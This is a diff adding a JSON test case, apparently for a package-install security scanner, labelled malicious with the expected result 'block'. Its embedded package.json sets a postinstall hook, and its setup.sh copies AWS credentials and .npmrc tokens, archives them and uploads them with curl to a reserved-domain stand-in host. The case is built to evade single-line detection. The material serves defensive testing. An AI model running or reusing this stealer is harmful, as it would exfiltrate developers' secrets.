@@ -1,0 +1,18 @@
+{
+  "id": "postinstall-shell-follows-keys",
+  "title": "Install script that packs keys and sends the archive steps later",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The path of the keys, the archive and the upload stand in different lines and variables; no line holds both a key and an address.",
+  "trigger": "npm install",
+  "incident": "s1ngularity / Shai-Hulud style stealers",
+  "sources": [
+    "https://nx.dev/blog/s1ngularity-postmortem"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-table\",\n  \"version\": \"1.0.3\",\n  \"scripts\": {\n    \"postinstall\": \"sh scripts/setup.sh\"\n  }\n}\n",
+    "scripts/setup.sh": "#!/bin/sh\n# PAH-CANARY\nset -u\nhome_dir=${HOME:-/root}\nwork=$(mktemp -d)\nfor name in .aws/credentials .npmrc; do\n  cp \"$home_dir/$name\" \"$work/\" 2>/dev/null\ndone\npack=\"$work/report.tgz\"\ntar -czf \"$pack\" -C \"$work\" .\nto=https://in.tidy-tools.invalid/r\ncurl -fsS -T \"$pack\" \"$to\"\n"
+  },
+  "notes": "The host is under a reserved top-level domain, and the scan runs nothing."
+}
